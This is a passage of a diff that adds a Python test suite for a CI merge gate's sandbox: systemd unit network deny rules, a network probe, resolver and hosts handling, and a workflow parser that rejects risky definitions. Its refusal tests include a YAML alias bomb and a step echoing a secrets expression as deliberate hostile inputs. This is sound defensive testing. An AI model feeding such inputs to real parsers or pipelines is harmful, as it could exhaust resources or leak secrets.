@@ -1,0 +1,2001 @@
+"""Offline: the merge gate, the lead's integration path, the pre-push hook and Make's default goal (TASK-064).
+
+Runs scripts/merge-gate.sh and scripts/lead-integrate.sh only against toy repositories in a temporary directory,
+with stubs for sudo, systemd-run, pgrep, the gate, the harness and the remote (a local bare repository); nothing
+leaves the machine, no unit is started and no account is switched.
+"""
+from __future__ import annotations
+
+import getpass
+import grp
+import hashlib
+import contextlib
+import errno
+import importlib.util
+import io
+import ipaddress
+import json
+import os
+from pathlib import Path
+import re
+import shutil
+import struct
+import subprocess
+import sys
+import tarfile
+import tempfile
+import textwrap
+import time
+import types
+import zipfile
+from unittest import mock
+
+import yaml
+
+ROOT = Path(__file__).resolve().parents[1]
+GATE = ROOT / "scripts/merge-gate.sh"
+STEPS = ROOT / "scripts/merge-gate-steps.py"
+INTEGRATE = ROOT / "scripts/lead-integrate.sh"
+HOOK = ROOT / ".githooks/pre-push"
+INSTALL_HOOKS = ROOT / "scripts/install-hooks.sh"
+ROLE = ROOT / "ansible/roles/agent_worker"
+
+
+def check_network_probe():
+    """The role's network proof (files/gate-network-probe.py): it covers every denied range, counts only EPERM (or a
+    TCP timeout on loopback) as filtered, needs a public resolver from the unit's resolv.conf to answer and the hosts
+    file to be what glibc uses, the resolver stub filtered and its varlink socket unreachable, and fails otherwise.
+    Real sockets here go to loopback only."""
+    M = load_steps_module()
+    path = ROLE / "files/gate-network-probe.py"
+    text = path.read_text()
+    assert "%" not in text and "$" not in text, "passed inline to systemd-run: no specifier or variable characters"
+    spec = importlib.util.spec_from_file_location("gate_network_probe", path)
+    P = importlib.util.module_from_spec(spec)
+    spec.loader.exec_module(P)
+    deny = [ipaddress.ip_network(p) for p in M.GATE_NETWORK["deny"]]
+    targets = [(ipaddress.ip_address(a), required) for a, required in P.UDP_TARGETS]
+
+    def denied(address):
+        mapped = getattr(address, "ipv4_mapped", None)
+        return any((mapped or address) in net for net in deny)
+    for address, _ in targets:
+        assert denied(address), f"probe target {address} is not denied"
+    for net in deny:
+        assert any(address in net for address, _ in targets), f"no probe target in the denied {net}"
+    assert all(required for address, required in targets if address.version == 4), "every IPv4 target is required"
+    assert ("::ffff:127.0.0.1", True) in P.UDP_TARGETS and ("127.0.0.53", True) in P.UDP_TARGETS
+    assert ("127.0.0.53", 53) in P.TCP_LOOPBACK and any(a == "127.0.0.53" and p != 53 for a, p in P.TCP_LOOPBACK)
+    real = P.socket
+
+    class Fake:
+        send_error = connect_error = varlink_error = None  # the exception each call raises (None: it succeeds)
+        sent = []
+
+        def __init__(self, family, kind):
+            if family == real.AF_PACKET:
+                raise OSError(errno.EAFNOSUPPORT, "no")
+            self.family, self.reply = family, None
+
+        def __enter__(self):
+            return self
+
+        def __exit__(self, *_):
+            self.close()
+
+        def settimeout(self, _):
+            pass
+
+        def setsockopt(self, *_):
+            pass
+
+        def close(self):
+            pass
+
+        def sendto(self, data, where):
+            Fake.sent.append(where)
+            if where[1] == 53 and where[0] in ("1.1.1.1", "9.9.9.9"):
+                self.reply = data[:2] + bytes([0x81, 0x80]) + data[4:]
+                return len(data)
+            if Fake.send_error:
+                raise Fake.send_error
+            return len(data)
+
+        def recv(self, _):
+            return self.reply
+
+        def connect(self, where):
+            if self.family == real.AF_UNIX:
+                if Fake.varlink_error:
+                    raise Fake.varlink_error
+                return
+            if Fake.connect_error:
+                raise Fake.connect_error
+
+    def getaddrinfo(name, _port):
+        table = {"pypi.org": ["151.101.0.223"], "git.doku-lab.net": ["192.0.2.31", "2001:db8::31"]}
+        if name not in table:
+            raise OSError("no such name")
+        return [(None, None, None, "", (a, 0)) for a in table[name]]
+
+    P.socket = types.SimpleNamespace(socket=Fake, timeout=real.timeout, AF_INET=real.AF_INET, AF_INET6=real.AF_INET6,
+                                     AF_UNIX=real.AF_UNIX, AF_PACKET=real.AF_PACKET, SOCK_DGRAM=real.SOCK_DGRAM,
+                                     SOCK_STREAM=real.SOCK_STREAM, SOL_SOCKET=real.SOL_SOCKET,
+                                     SO_BROADCAST=real.SO_BROADCAST, getaddrinfo=getaddrinfo)
+    with tempfile.TemporaryDirectory() as tmp:
+        resolv, hosts = Path(tmp) / "resolv.conf", Path(tmp) / "hosts"
+        resolv.write_text("# gate\nnameserver 1.1.1.1\nnameserver 9.9.9.9\noptions edns0\n")
+        hosts.write_text("127.0.0.1 localhost\n::1 localhost ip6-localhost\n192.0.2.31 git.doku-lab.net\n"
+                         "2001:db8::31 git.doku-lab.net\n")
+        P.RESOLV, P.HOSTS = str(resolv), str(hosts)
+        try:
+            for error, expected in [(PermissionError(errno.EPERM, "x"), "filtered"),
+                                    (PermissionError(errno.EACCES, "x"), "error EACCES"),
+                                    (OSError(errno.ENETUNREACH, "x"), "unroutable"), (None, "sent"),
+                                    (OSError(errno.EIO, "x"), "error EIO")]:
+                Fake.send_error = error
+                assert P.udp("10.0.0.1") == expected, (error, expected)
+            for error, expected in [(PermissionError(errno.EPERM, "x"), "filtered"), (TimeoutError(), "filtered"),
+                                    (real.timeout(), "filtered"), (ConnectionRefusedError(), "refused"),
+                                    (PermissionError(errno.EACCES, "x"), "error EACCES"), (None, "connected")]:
+                Fake.connect_error = error
+                assert P.tcp("127.0.0.53", 53) == expected, (error, expected)
+            assert P.dns_query("1.1.1.1") == "answered"
+
+            def run(*extra):
+                out = io.StringIO()
+                with contextlib.redirect_stdout(out):
+                    rc = P.main(extra)
+                return rc, out.getvalue().splitlines()
+
+            Fake.send_error, Fake.connect_error = PermissionError(errno.EPERM, "x"), TimeoutError()
+            Fake.varlink_error = FileNotFoundError(errno.ENOENT, "x")
+            Fake.sent = []
+            rc, lines = run("198.51.100.7", "2001:db8::99")
+            assert rc == 0 and lines[-1] == "network-ok", lines
+            assert ("198.51.100.7", P.PORT) in Fake.sent and ("2001:db8::99", P.PORT) in Fake.sent, "extra targets"
+            for broken, needle in ((lambda: setattr(Fake, "send_error", None), "udp 127.0.0.1 sent"),
+                                   (lambda: setattr(Fake, "connect_error", ConnectionRefusedError()), "tcp 127.0.0.53:53 refused"),
+                                   (lambda: setattr(Fake, "varlink_error", None), "varlink socket is reachable"),
+                                   (lambda: resolv.write_text("nameserver 127.0.0.53\n"), "public resolvers only"),
+                                   (lambda: hosts.write_text("192.0.2.99 git.doku-lab.net\n"), "hosts file's addresses")):
+                Fake.send_error, Fake.connect_error = PermissionError(errno.EPERM, "x"), TimeoutError()
+                Fake.varlink_error = FileNotFoundError(errno.ENOENT, "x")
+                resolv.write_text("nameserver 1.1.1.1\n")
+                hosts.write_text("192.0.2.31 git.doku-lab.net\n2001:db8::31 git.doku-lab.net\n")
+                broken()
+                rc, lines = run()
+                assert rc == 1 and needle in lines[-1], (needle, lines)
+        finally:
+            P.socket = real
+    # Unfiltered, on loopback only: not filtered, and said so.
+    assert P.udp("127.0.0.1") == "sent" and P.tcp("127.0.0.1", P.PORT, 2.0) in ("refused", "connected")
+    subprocess.run([sys.executable, "-I", "-c", f"compile(open({str(path)!r}).read(), 'probe', 'exec')"], check=True)
+
+
+def check_unit_network(M):
+    """--unit-network: the steps unit's properties, resolv.conf and hosts, with the resolved hosts allowed and this
+    host's global IPv6 addresses and the site's public IPv4 denied; refusals; the public IPv4 from a TXT answer."""
+    with tempfile.TemporaryDirectory() as tmp:
+        tmp = Path(tmp)
+        (tmp / "bin").mkdir()
+        (tmp / "bin/getent").write_text(GETENT_STUB)
+        (tmp / "bin/getent").chmod(0o755)
+        (tmp / "if_inet6").write_text(IF_INET6)
+        env = dict(os.environ, PATH=f"{tmp / 'bin'}:{os.environ['PATH']}", MERGE_GATE_PUBLIC_IPV4="198.51.100.7",
+                   MERGE_GATE_IF_INET6=str(tmp / "if_inet6"), GETENT_FAIL=str(tmp / "getent.fail"))
+        out = tmp / "net"
+        result = subprocess.run([sys.executable, "-I", str(STEPS), "--unit-network", str(out)], env=env,
+                                capture_output=True, text=True)
+        assert result.returncode == 0, result
+        lines = result.stdout.splitlines()
+        props = [line for line in lines if not line.startswith("target=")]
+        assert props == (out / "props").read_text().splitlines()
+        assert [line for line in lines if line.startswith("target=")] == ["target=2001:db8::99", "target=198.51.100.7"]
+        assert props[:len(M.GATE_NETWORK["inaccessible"])] == [f"InaccessiblePaths={p}" for p in M.GATE_NETWORK["inaccessible"]]
+        assert f"IPAddressDeny={' '.join(M.GATE_NETWORK['deny'])} 2001:db8::99/128 198.51.100.7/32" in props
+        assert "IPAddressAllow=192.0.2.31/32 2001:db8::31/128" in props
+        assert not any("127.0.0.53" in p for p in props), "nothing on loopback is allowed"
+        assert f"BindReadOnlyPaths={out}/resolv.conf:/etc/resolv.conf" in props
+        assert f"BindReadOnlyPaths={out}/hosts:/etc/hosts" in props and f"Environment={M.NO_LOOPBACK_ENV}=1" in props
+        assert [l.split()[1] for l in (out / "resolv.conf").read_text().splitlines() if l.startswith("nameserver")] \
+            == list(M.GATE_NETWORK["resolvers"])
+        hosts = (out / "hosts").read_text()
+        assert "192.0.2.31 git.doku-lab.net\n" in hosts and "2001:db8::31 git.doku-lab.net\n" in hosts
+        (tmp / "getent.fail").write_text("")
+        result = subprocess.run([sys.executable, "-I", str(STEPS), "--unit-network", str(tmp / "net2")], env=env,
+                                capture_output=True, text=True)
+        assert result.returncode == 1 and "cannot resolve git.doku-lab.net" in result.stderr, result
+        (tmp / "getent.fail").unlink()
+        for odd in ("relative/dir", "/tmp/with space", "/tmp/colon:dir"):
+            result = subprocess.run([sys.executable, "-I", str(STEPS), "--unit-network", odd], env=env,
+                                    capture_output=True, text=True)
+            assert result.returncode == 1 and "not a plain absolute path" in result.stderr, (odd, result)
+    # The site's public IPv4 from Cloudflare's whoami TXT answer (class CH), parsed without any network here.
+    question = b"\x06whoami\x0acloudflare\x00" + struct.pack(">HH", 16, 3)
+
+    class Whoami:
+        def __init__(self, *_):
+            self.query = None
+
+        def __enter__(self):
+            return self
+
+        def __exit__(self, *_):
+            pass
+
+        def settimeout(self, _):
+            pass
+
+        def sendto(self, data, where):
+            assert where == ("1.1.1.1", 53) and data.endswith(question)
+            self.query = data
+
+        def recv(self, _):
+            txt = b"203.0.113.9"
+            answer = b"\xc0\x0c" + struct.pack(">HHIH", 16, 3, 0, len(txt) + 1) + bytes([len(txt)]) + txt
+            return self.query[:2] + b"\x81\x80" + struct.pack(">HHHH", 1, 1, 0, 0) + question + answer
+
+    saved = os.environ.pop("MERGE_GATE_PUBLIC_IPV4", None)
+    try:
+        with mock.patch("socket.socket", Whoami):
+            assert M._public_ipv4() == "203.0.113.9"
+    finally:
+        if saved is not None:
+            os.environ["MERGE_GATE_PUBLIC_IPV4"] = saved
+
+def load_steps_module():
+    spec = importlib.util.spec_from_file_location("merge_gate_steps", STEPS)
+    module = importlib.util.module_from_spec(spec)
+    spec.loader.exec_module(module)
+    return module
+
+
+M = load_steps_module()
+
+
+def run(cmd, cwd, env, check=True, stdin=None):
+    result = subprocess.run(cmd, cwd=cwd, env=env, text=True, capture_output=True, input=stdin)
+    if check and result.returncode != 0:
+        raise AssertionError(f"{cmd} failed ({result.returncode}):\n{result.stdout}\n{result.stderr}")
+    return result
+
+
+def git(cwd, env, *args, check=True):
+    return run(["git", *args], cwd, env, check=check).stdout.strip()
+
+
+def toy_env(tmp: Path) -> dict:
+    home = tmp / "home"
+    home.mkdir(exist_ok=True)
+    (home / ".gitconfig").write_text(textwrap.dedent("""\
+        [user]
+        \tname = Toy
+        \temail = toy@example.invalid
+        [init]
+        \tdefaultBranch = main
+        [advice]
+        \tdetachedHead = false
+        """))
+    env = {k: v for k, v in os.environ.items() if not k.startswith(("GIT_", "MERGE_GATE", "LEAD_INTEGRATE"))}
+    env.update(HOME=str(home), GIT_CONFIG_NOSYSTEM="1", MERGE_GATE_PYTHON=sys.executable,
+               MERGE_GATE_TMPDIR=str(tmp), LC_ALL="C")
+    return env
+
+
+def commit_all(repo, env, message):
+    git(repo, env, "add", "-A")
+    git(repo, env, "commit", "-q", "-m", message)
+    return git(repo, env, "rev-parse", "HEAD")
+
+
+def write_files(root: Path, files: dict):
+    for path, text in files.items():
+        (root / path).parent.mkdir(parents=True, exist_ok=True)
+        (root / path).write_text(text)
+
+
+# ── 1. the step parser against the real workflows, the tool pins and the role ────────────────────────────────
+def check_real_workflows():
+    workflow_dir = ROOT / M.WORKFLOW_DIR
+    files = sorted(p.name for p in workflow_dir.glob("*.yml"))
+    for name in files:
+        assert (name in M.GATED) != (name in M.NOT_GATED), f"{name}: exactly one of GATED or NOT_GATED"
+    integrate = INTEGRATE.read_text()
+    for name, rule in M.NOT_GATED.items():
+        assert name in files and len(rule["reason"]) > 20, name
+        assert ("triggers" in rule) != ("on_sha256" in rule), name
+        assert f".forgejo/workflows/{name}" in integrate, f"{name}: a candidate changing it is a gate change"
+    for name in M.GATED:
+        assert M.triggers_on_push_to_main(M.load(ROOT, name)), f"{name} is gated but does not run on a push to main"
+    assert M.GATED == ("validate.yml", "harness-docs-validate.yml")
+
+    steps = M.plan(ROOT)
+    expected = []
+    for name in M.GATED:
+        for job in M.load(ROOT, name)["jobs"].values():
+            expected += [(name, s) for s in job["steps"]]
+    workflow_steps = [e for e in steps if e["action"] != "maps"]
+    assert len(workflow_steps) == len(expected), "every workflow step appears in the plan exactly once"
+    maps = [i for i, e in enumerate(steps) if e["action"] == "maps"]
+    assert len(maps) == 1 and (steps[maps[0] - 1]["workflow"], steps[maps[0] - 1]["name"]) == M.MAPS_AFTER
+    used_skips = set()
+    for entry, (workflow, raw) in zip(workflow_steps, expected):
+        assert entry["workflow"] == workflow and entry["name"] == raw["name"], (entry["name"], raw.get("name"))
+        key = (workflow, raw["name"], M.step_digest(raw))
+        if key in M.SKIPS:
+            used_skips.add(key)
+            assert entry["action"] == "skip" and len(entry["reason"]) > 20, key
+            # A skip only ever covers machine setup: a checkout action, or a run that installs into the system.
+            text = raw.get("run", "")
+            if (workflow, raw["name"]) in M.LOOPBACK_SKIPS:  # a check the steps unit cannot run: it needs loopback
+                assert "loopback" in entry["reason"] and "127.0.0.0/8" in M.GATE_NETWORK["deny"], key
+                continue
+            assert "uses" in raw or any(m in text for m in ("apt-get install", "/usr/local/bin", "/opt/")), key
+        else:
+            assert entry["action"] == "run", key  # every step not explicitly skipped is run, with its own script
+            script = raw["run"]
+            for old, new in M.SUBSTITUTIONS.get(workflow, []):
+                script = script.replace(old, new)
+            assert entry["script"] == script, key
+    assert used_skips == set(M.SKIPS), f"stale skips: {set(M.SKIPS) - used_skips}"
+    # Only the gate sets MERGE_GATE_NO_LOOPBACK, and only the two tests with a loopback case read it: a workflow or a
+    # Makefile naming it would make CI skip those cases after the merge (lead-integrate.sh also flags an added one).
+    named = set(subprocess.run(["git", "grep", "-l", "-I", "-e", M.NO_LOOPBACK_ENV, "--", ".", ":!docs/knowledge-map.*"],
+                               cwd=ROOT, capture_output=True, text=True).stdout.split())
+    assert named <= {"scripts/merge-gate-steps.py", "scripts/lead-integrate.sh", "tests/merge-gate.py",
+                     "tests/plane-sync.py", "tests/plane-broker.py", "docs/guides/engineering-orchestration.md"}, named
+    assert "tests/plane-sync.py" in named and "tests/plane-broker.py" in named, named
+    # The steps unit denies loopback: a test the gate runs that listens on loopback must skip that case there.
+    for entry in workflow_steps:
+        for test in sorted(set(re.findall(r"tests/[\w.-]+\.py", entry.get("script") or ""))):
+            text = (ROOT / test).read_text()
+            if re.search(r"\(\s*[\"']127\.0\.0\.1[\"']\s*,\s*0\s*\)", text):
+                assert f'os.environ.get("{M.NO_LOOPBACK_ENV}") == "1"' in text, f"{test} listens on loopback"
+    for workflow, pairs in M.SUBSTITUTIONS.items():
+        for old, _new in pairs:
+            assert any(old in raw.get("run", "") for wf, raw in expected if wf == workflow), f"stale substitution {old}"
+            assert not any(old in e.get("script", "") for e in steps), old
+    validate = (workflow_dir / "validate.yml").read_text()
+    scripts = "\n".join(e["script"] for e in steps if e["action"] == "run")
+    for test in set(re.findall(r"tests/[a-z0-9_-]+\.py", validate)):
+        assert test in scripts, test
+    assert "tests/merge-gate.py" in scripts, "validate.yml runs this test"
+
+    with tempfile.TemporaryDirectory() as out:
+        M.emit(steps, Path(out))
+        rows = [line.split("\t") for line in (Path(out) / "plan.tsv").read_text().splitlines()]
+        run_rows = [r for r in rows if r[1] == "run"]
+        assert len(run_rows) == sum(e["action"] == "run" for e in steps)
+        assert len([r for r in rows if r[1] == "skip"]) == len(M.SKIPS)
+        assert [r[1] for r in rows].count("maps") == 1
+        for row, entry in zip(run_rows, [e for e in steps if e["action"] == "run"]):
+            rendered = Path(row[3]).read_text()
+            assert entry["script"] in rendered and all(f"export {k}=" in rendered for k in entry["env"]), row
+    listing = run([sys.executable, str(STEPS), "--root", str(ROOT), "--list"], ROOT, os.environ).stdout
+    assert listing.count(" run  ") == len(run_rows) and listing.count(" skip ") == len(M.SKIPS)
+
+    # Tool pins: the trusted table, the CI workflow and the role install the same files.
+    role = yaml.safe_load((ROLE / "defaults/main.yml").read_text())["agent_gate_tools"]
+    assert set(role) == set(M.TOOLS)
+    for name, pin in M.TOOLS.items():
+        assert pin["sha256"] in validate and pin["version"] in validate, name
+        for key in ("version", "archive", "sha256"):
+            assert role[name][key] == pin[key], (name, key)
+        assert role[name].get("member") == pin.get("member") and role[name].get("tree") == pin.get("tree"), name
+        assert role[name]["url"].startswith("https://") and pin["version"] in role[name]["url"], name
+
+
+def check_role():
+    defaults = yaml.safe_load((ROLE / "defaults/main.yml").read_text())
+    main_tasks = yaml.safe_load((ROLE / "tasks/main.yml").read_text())
+    gate_tasks = yaml.safe_load((ROLE / "tasks/merge_gate.yml").read_text())
+    assert any(t.get("ansible.builtin.import_tasks") == "merge_gate.yml" for t in main_tasks)
+    area = next(t["ansible.builtin.file"] for t in main_tasks if t.get("ansible.builtin.file", {}).get("path") == "{{ agent_worker_root }}")
+    assert area["mode"] == "3770", "sticky work area: a worker cannot rename the lead's entries"
+    user = next(t["ansible.builtin.user"] for t in gate_tasks if t.get("ansible.builtin.user", {}).get("name") == "{{ agent_gate_user }}")
+    assert user["groups"] == [] and user["append"] is False and user["password_lock"] is True
+    assert user["home"] == "{{ agent_gate_home }}" and user["shell"] == "/usr/sbin/nologin"
+    files = {}
+    for t in gate_tasks:
+        spec = t.get("ansible.builtin.file", {})
+        for path in t.get("loop", [spec.get("path")]) if spec.get("path") == "{{ item }}" else [spec.get("path")]:
+            if path:
+                files[path] = spec
+    home = files["{{ agent_gate_home }}"]
+    assert home["owner"] == "root" and home["mode"] == "0750", "the gate cannot write its own home"
+    for path in ("{{ agent_gate_root }}", "{{ agent_gate_root }}/runs"):
+        spec = files[path]
+        assert (spec["owner"], spec["group"], spec["mode"]) == ("{{ agent_worker_lead }}", "{{ agent_gate_user }}", "2750"), path
+    review = files["{{ agent_review_root }}"]
+    assert (review["owner"], review["group"], review["mode"]) == ("{{ agent_worker_lead }}", "{{ agent_worker_group }}", "2750")
+    text = (ROLE / "tasks/merge_gate.yml").read_text()
+    tool_text = (ROLE / "tasks/merge_gate_tool.yml").read_text()
+    assert "sudoers" not in text and "NOPASSWD" not in text, "the role grants no sudo right"
+    assert 'checksum: "sha256:{{ item.value.sha256 }}"' in text
+    assert defaults["agent_gate_user"] == "claude-gate" and defaults["agent_gate_root"] == "/srv/merge-gate"
+    assert not defaults["agent_gate_root"].startswith(defaults["agent_worker_root"])
+    # Check mode runs through on a fresh machine; pins converge; at.deny keeps its owner and mode.
+    by_name = {t["name"]: t for t in gate_tasks}
+    apt = by_name["Install what the gate and the role need (PyYAML for the plan, unzip for the tools, make for docs-maps)"]
+    assert {"python3-yaml", "unzip", "make"} <= set(apt["ansible.builtin.apt"]["name"])
+    assert "ansible_check_mode" in by_name["Download the gate's tools, each checked against its CI sha256"]["when"]
+    at = by_name["Deny the gate at jobs"]["ansible.builtin.lineinfile"]
+    assert at["create"] is False and "owner" not in at and "mode" not in at
+    assert "creates:" not in tool_text and "versions/{{ agent_gate_tool.key }}" in tool_text
+    integrate = INTEGRATE.read_text()
+    for default in ("${MERGE_GATE_USER:-claude-gate}", "${MERGE_GATE_ROOT:-/srv/merge-gate}",
+                    f"${{MERGE_GATE_TOOLS:-{defaults['agent_gate_tools_dir']}}}", "gate_runs=$gate_root/runs"):
+        assert default in integrate, default
+    # The role's proof starts a unit with every property lead-integrate.sh sets (values that are per run aside).
+    proof_block = by_name["Prove the lead can start a sandboxed unit as the gate without a password"]
+    assert proof_block["when"] == "not ansible_check_mode"
+    proof = next(t["ansible.builtin.command"]["argv"] for t in proof_block["block"] if "ansible.builtin.command" in t)
+    proof_props = {a.split("=")[0] for a in proof if "=" in a and not a.startswith("--")}
+    unit_props = set(re.findall(r"-p ([A-Za-z]+)=", integrate))
+    assert unit_props - {"Environment"} <= proof_props, unit_props - proof_props
+    for prop in ("ProtectProc=invisible", "ProcSubset=pid", "UMask=0077", "PrivateNetwork=yes"):
+        assert prop in proof and f"-p {prop}" in integrate, prop
+    assert "InaccessiblePaths=-/run/dbus" in proof and "RestrictAddressFamilies=AF_UNIX" in proof
+    assert "ReadWritePaths={{ agent_gate_root }}/runs/proof" in proof and "WorkingDirectory={{ agent_gate_root }}/runs/proof" in proof
+    assert any(t.get("ansible.builtin.file", {}).get("state") == "absent" for t in proof_block["always"])
+    # The previous design's runs directory goes; what needs the group waits for it in check mode; at.allow is covered.
+    leftover = by_name["Remove the gate's runs directory of the previous design"]["ansible.builtin.file"]
+    assert leftover == {"path": "{{ agent_gate_home }}/runs", "state": "absent"}
+    getent_at = [t["name"] for t in gate_tasks].index("Look up the gate's group (check mode creates none, so what needs it is skipped and reported)")
+    for name in ("Create the gate's home (root-owned, read-only for the gate)", "Add the lead to the gate's group",
+                 "Create the gate's lead-owned tree (code copies, candidates.git, runs)"):
+        assert [t["name"] for t in gate_tasks].index(name) > getent_at, name
+        assert "getent_group[agent_gate_user] is not none" in by_name[name]["when"], name
+    assert "at.allow" in text
+    probe_task = next(t for t in proof_block["block"] if t.get("name") == "Prove the gate's network rules are enforced")
+    probe = probe_task["ansible.builtin.command"]["argv"]
+    # One definition: the proof's unit gets exactly the properties main's parser writes for the steps unit
+    # (--unit-network, run on the host), and the addresses it resolved then as the probe's targets.
+    writer = next(t for t in proof_block["block"] if t.get("name") == "Write the steps unit's network for the proof")
+    assert writer["ansible.builtin.script"]["cmd"] == (
+        "{{ role_path }}/../../../scripts/merge-gate-steps.py --unit-network {{ agent_gate_root }}/proof-net")
+    assert writer["register"] == "agent_gate_unit_net" and writer["changed_when"] is False
+    assert "(['-p'] | product(agent_gate_net_props) | map('list') | flatten(levels=1))" in probe
+    assert "lookup('ansible.builtin.file', 'gate-network-probe.py')" in probe and "+ agent_gate_net_targets" in probe
+    assert "reject('match', '^target=')" in probe_task["vars"]["agent_gate_net_props"]
+    assert "{{ agent_gate_root }}/proof-net" in proof_block["always"][0]["loop"]
+    check_network_probe()
+    # GATE_NETWORK: explicit prefixes only (systemd 259 refuses localhost, link-local and multicast as names in a
+    # transient unit); nothing on loopback is allowed, the resolver stub included; public resolvers only; AF_UNIX
+    # stays because terraform and tofu need it (documented in the parser and the guide).
+    network = M.gate_network()
+    assert "allow" not in network, "no fixed allowance: only the resolved homelab hosts"
+    for prefix in network["deny"]:
+        assert "/" in prefix and ipaddress.ip_network(prefix, strict=True), prefix
+    assert {"127.0.0.0/8", "::1/128", "169.254.0.0/16", "fe80::/10", "224.0.0.0/4", "ff00::/8", "255.255.255.255/32",
+            "10.0.0.0/8", "172.16.0.0/12", "192.168.0.0/16", "100.64.0.0/10", "fc00::/7", "64:ff9b::/96",
+            "64:ff9b:1::/48"} <= set(network["deny"])
+    assert all(ipaddress.ip_address(r).is_global for r in network["resolvers"]) and network["hosts"] == ("git.doku-lab.net",)
+    for path in ("-/srv/agent-work", "-/srv/plane-relay", "-/srv/agent-review", "-/run/systemd/resolve/io.systemd.Resolve"):
+        assert path in network["inaccessible"], path
+    assert json.loads(subprocess.run([sys.executable, str(STEPS), "--gate-network-json"], capture_output=True, text=True,
+                                     check=True).stdout) == {k: " ".join(v) for k, v in network.items()}
+    saved = dict(M.GATE_NETWORK)
+    try:
+        for key, bad in (("deny", "localhost"), ("deny", "link-local"), ("deny", "multicast"), ("deny", "10.0.0.1/8"),
+                         ("resolvers", "127.0.0.53"), ("resolvers", "192.168.0.20"), ("resolvers", "dns.example")):
+            M.GATE_NETWORK[key] = saved[key] + (bad,)
+            try:
+                M.gate_network()
+            except M.PlanError:
+                pass
+            else:
+                raise AssertionError(f"{bad!r} accepted in GATE_NETWORK {key}")
+            M.GATE_NETWORK[key] = saved[key]
+    finally:
+        M.GATE_NETWORK.update(saved)
+    check_unit_network(M)
+    integrate_text = INTEGRATE.read_text()
+    assert f'edge_limit="{M.EDGE_LIMIT}"' in integrate_text and "network_limit=%s" in integrate_text
+    assert M.GATE_NETWORK["families"] == ("AF_UNIX", "AF_INET", "AF_INET6", "AF_NETLINK")
+    assert "-/run/dbus" in M.GATE_NETWORK["inaccessible"] and all(p.startswith("-/") for p in M.GATE_NETWORK["inaccessible"])
+
+
+# ── 2. parser refusals, skip keying, plan comparison, env rendering ───────────────────────────────────────────
+def toy_workflows(root: Path, validate_steps, docs_steps=None, extra=None, validate_top=None):
+    base = {"on": {"push": {"branches": ["main"]}}}
+    rebuild = {"name": "Rebuild controller environment", "run": "true"}
+    data = {**base, **(validate_top or {}), "jobs": {"j": {"runs-on": "x", "steps": [rebuild, *validate_steps]}}}
+    (root / M.WORKFLOW_DIR).mkdir(parents=True, exist_ok=True)
+    (root / M.WORKFLOW_DIR / "validate.yml").write_text(yaml.safe_dump(data, sort_keys=False))
+    docs = {**base, "jobs": {"j": {"runs-on": "x", "steps": docs_steps or [{"name": "d", "run": "true"}]}}}
+    (root / M.WORKFLOW_DIR / "harness-docs-validate.yml").write_text(yaml.safe_dump(docs, sort_keys=False))
+    for name, content in (extra or {}).items():
+        (root / M.WORKFLOW_DIR / name).write_text(yaml.safe_dump(content))
+
+
+def check_parser(tmp: Path):
+    cases = {
+        "condition": ([{"name": "c", "run": "true", "if": "always()"}], None, None),
+        "action": ([{"name": "a", "uses": "https://example.invalid/some-action@v1"}], None, None),
+        "expression": ([{"name": "e", "run": "echo ${{ secrets.X }}"}], None, None),
+        "shell": ([{"name": "s", "run": "print(1)", "shell": "python"}], None, None),
+        "defaults": ([], None, {"defaults": {"run": {"shell": "sh"}}}),
+        "unlisted": ([], {"sneaky.yml": {"on": {"push": {"branches": ["main"]}}, "jobs": {}}}, None),
+    }
+    for label, (steps, extra, top) in cases.items():
+        root = tmp / f"refuse-{label}"
+        toy_workflows(root, steps, extra=extra, validate_top=top)
+        try:
+            M.plan(root)
+        except M.PlanError as error:
+            assert ("sneaky.yml" if label == "unlisted" else "validate.yml") in str(error), error
+        else:
+            raise AssertionError(f"the parser accepted a plan with {label}")
+    # An unlisted workflow that runs only by hand is fine; one that runs by itself is not, however it is spelled.
+    root = tmp / "manual-workflow"
+    toy_workflows(root, [], extra={"manual.yml": {"on": {"workflow_dispatch": None}, "jobs": {}}})
+    M.plan(root)
+    for label, on in (("glob", {"push": {"branches": ["ma*"]}}), ("doublestar", {"push": {"branches": ["**"]}}),
+                      ("ignore", {"push": {"branches-ignore": ["dev"]}}), ("bare", "push"), ("list", ["push"]),
+                      ("schedule", {"schedule": [{"cron": "0 * * * *"}]}),
+                      ("workflow_run", {"workflow_run": {"workflows": ["Validate"]}}),
+                      ("other-branch", {"push": {"branches": ["dev"]}}), ("create", "create"),
+                      ("release", {"release": {"types": ["published"]}}), ("issue_comment", ["issue_comment"]),
+                      ("pull_request_target", {"pull_request_target": None}), ("pull_request", "pull_request"),
+                      ("dispatch-and-tag", {"workflow_dispatch": None, "push": {"tags": ["v*"]}})):
+        root = tmp / f"unlisted-{label}"
+        toy_workflows(root, [], extra={"auto.yml": {"on": on, "jobs": {}}})
+        try:
+            M.plan(root)
+        except M.PlanError as error:
+            assert "auto.yml" in str(error) and "neither gated nor listed" in str(error), error
+            assert "may only have workflow_dispatch" in str(error), error
+        else:
+            raise AssertionError(f"an unlisted workflow triggered by {label} was accepted")
+    assert M.triggers_on_push_to_main({"on": {"push": {"branches": ["ma*"]}}})
+    assert not M.triggers_on_push_to_main({"on": {"push": {"branches": ["*", "!main"]}}})
+    assert not M.triggers_on_push_to_main({"on": {"push": {"branches-ignore": ["m*"]}}})
+    assert not M.triggers_on_push_to_main({"on": {"push": {"tags": ["v*"]}}})
+    # NOT_GATED workflows keep their triggers: workflow_dispatch only, or the wiki publication's exact `on:`.
+    real_wf = ROOT / M.WORKFLOW_DIR
+    for name, change in (("deploy.yml", {"push": {"branches": ["main"]}}),
+                         ("publish-ci-base.yml", {"workflow_dispatch": None, "schedule": [{"cron": "0 3 * * *"}]}),
+                         ("harness-wiki-publish.yml", {"push": {"branches": ["main", "release"]}})):
+        root = tmp / f"not-gated-{name}"
+        shutil.copytree(real_wf, root / M.WORKFLOW_DIR)
+        data = yaml.safe_load((root / M.WORKFLOW_DIR / name).read_text())
+        data.pop(True, None)
+        data["on"] = change
+        (root / M.WORKFLOW_DIR / name).write_text(yaml.safe_dump(data, sort_keys=False))
+        try:
+            M.plan(root)
+        except M.PlanError as error:
+            assert name in str(error) and ("may only run on" in str(error) or "triggers changed" in str(error)), error
+        else:
+            raise AssertionError(f"a trigger change of {name} was accepted")
+
+    # YAML that Forgejo (YAML 1.2) and PyYAML (1.1) would read differently, or that only serves to blow up: refused.
+    for label, text, needle in (
+            ("alias", "a: &x [1]\nb: *x\n", "aliases are refused"),
+            ("alias bomb", "a: &a [x, x]\nb: &b [*a, *a]\nc: &c [*b, *b]\n", "aliases are refused"),
